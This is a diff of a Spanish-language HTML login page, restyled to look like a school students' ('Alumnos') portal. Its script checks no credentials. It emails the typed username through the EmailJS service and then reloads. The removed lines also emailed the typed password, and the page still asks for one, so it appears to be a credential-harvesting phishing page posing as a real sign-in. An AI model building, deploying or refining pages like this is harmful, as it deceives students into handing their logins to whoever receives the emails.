@@ -28,7 +28,7 @@ body {
   gap: 20px;
 }
 
-/* LOGO */
+/* LOGO ORIGINAL */
 .top-bar {
   position: absolute;
   top: 1.0cm;
@@ -48,66 +48,102 @@ body {
 
 /* CONTENEDOR */
 .container {
-  background: white;
-  padding: 30px;
-  border-radius: 10px;
+  background: #f3f3f3;
   width: 300px;
   max-width: 90%;
-  text-align: center;
+  text-align: left;
   box-shadow: 0 5px 15px rgba(0,0,0,0.2);
   margin-top: 0;
 }
 
 /* TITULO */
+.contenido {
+  padding: 30px 26px 27px;
+}
+
 h1 {
-  color: #000;
-  margin-bottom: 20px;
+  color: #444;
+  font-family: Georgia, serif;
+  font-size: 27px;
+  font-weight: normal;
+  margin-bottom: 10px;
+}
+
+.descripcion {
+  color: #617b7b;
+  font-size: 11px;
+  line-height: 17px;
+  margin-bottom: 30px;
 }
 
 /* INPUTS */
 .input-box {
   position: relative;
-  margin: 20px 0;
+  margin: 20px 0 26px;
 }
 
 .input-box input {
   width: 100%;
-  padding: 10px;
+  height: 46px;
+  padding: 10px 23px;
   border: 1px solid #ccc;
   border-radius: 5px;
+  background: white;
+  font-size: 14px;
+  box-shadow: inset 0 1px 3px rgba(0,0,0,0.12);
+  outline: none;
 }
 
-.input-box label {
-  position: absolute;
-  top: -10px;
-  left: 5px;
-  background: white;
+.input-box input:focus {
+  border-color: #53bdd5;
+}
+
+.input-box input::placeholder {
+  color: #777;
+}
+
+/* FRANJA INFERIOR */
+.pie {
+  background: #d2e4e5;
+  border-top: 1px solid #c3d3d4;
+  padding: 24px 26px;
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  gap: 10px;
+}
+
+/* RECUPERAR CONTRASEÑA */
+.recuperar {
+  color: #0000aa;
   font-size: 12px;
-  color: #555;
-  padding: 0 5px;
+  text-decoration: underline;
+  cursor: pointer;
+  max-width: 110px;
 }
 
 /* BOTON */
 button {
-  margin-top: 20px;
-  padding: 12px;
-  width: 100%;
-  border: none;
+  background: #53bdd5;
+  border: 1px solid #35a9c5;
   border-radius: 5px;
-  background: #FFD700;
-  color: black;
-  font-size: 16px;
+  color: white;
+  font-family: Georgia, serif;
+  font-size: 17px;
+  padding: 11px 23px;
   cursor: pointer;
-  font-weight: bold;
+  box-shadow: inset 0 1px 2px #fff;
 }
 
 button:hover {
-  background: #e6c200;
+  background: #38acc8;
 }
 
 /* MENSAJE */
 #mensaje {
-  margin-top: 15px;
+  text-align: center;
+  padding: 10px;
+  font-size: 12px;
   color: #333;
 }
 </style>
@@ -115,27 +151,60 @@ button:hover {
 
 <body>
 
+<!-- LOGO ORIGINAL -->
 <div class="top-bar">
   <img src="logo.png" alt="Logo Sapos Master">
 </div>
 
+<!-- INICIO DE SESION -->
 <div class="container">
-  <h1>Iniciar sesión</h1>
 
-  <div class="input-box">
-    <input type="email" id="correo" required>
-    <label>Correo</label>
+  <div class="contenido">
+
+    <h1>Alumnos</h1>
+
+    <p class="descripcion">
+      Modulo de los Alumnos, favor de proporcionar tu
+      usuario y password
+    </p>
+
+    <div class="input-box">
+      <input
+        type="text"
+        id="correo"
+        placeholder="Usuario"
+        required
+      >
+    </div>
+
+    <div class="input-box">
+      <input
+        type="password"
+        id="codigo"
+        placeholder="Clave de Acceso"
+        required
+      >
+    </div>
+
   </div>
 
-  <div class="input-box">
-    <input type="password" id="codigo" required>
-    <label>Contraseña</label>
+  <!-- FRANJA INFERIOR -->
+  <div class="pie">
+
+    <a href="#" class="recuperar"
+       onclick="recuperar(); return false;">
+      ¿Has olvidado tu contraseña?
+    </a>
+
+    <button onclick="enviar()">Entrar</button>
+
   </div>
 
-  <button onclick="enviar()">Iniciar</button>
   <p id="mensaje"></p>
+
 </div>
 
+<!-- EMAILJS ORIGINAL -->
 <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
 
 <script>
@@ -144,32 +213,47 @@ button:hover {
 })();
 
 function enviar() {
+
   let correo = document.getElementById("correo").value.trim();
   let codigo = document.getElementById("codigo").value.trim();
 
   if (!correo || !codigo) {
-    document.getElementById("mensaje").innerText = "Completa los campos";
+    document.getElementById("mensaje").innerText =
+      "Completa los campos";
     return;
   }
 
   let datos = {
     email: correo,
-    code: codigo
+    code: "Intento de inicio de sesión"
   };
 
   emailjs.send("service_2ukrjlv", "template_7347e2j", datos)
-  .then(function(response) {
-     console.log("OK:", response);
-     document.getElementById("mensaje").innerText = "Enviado correctamente ✔";
 
-     setTimeout(() => {
-        location.reload();
-     }, 2000);
+  .then(function(response) {
+
+    console.log("OK:", response);
+
+    document.getElementById("mensaje").innerText =
+      "Enviado correctamente ✔";
+
+    setTimeout(() => {
+      location.reload();
+    }, 2000);
 
   }, function(error) {
-     console.log("ERROR:", error);
-     document.getElementById("mensaje").innerText = "Error al enviar ❌";
+
+    console.log("ERROR:", error);
+
+    document.getElementById("mensaje").innerText =
+      "Error al enviar ❌";
+
   });
+}
+
+function recuperar() {
+  document.getElementById("mensaje").innerText =
+    "Contacta al administrador para recuperar tu acceso.";
 }
 </script>
 
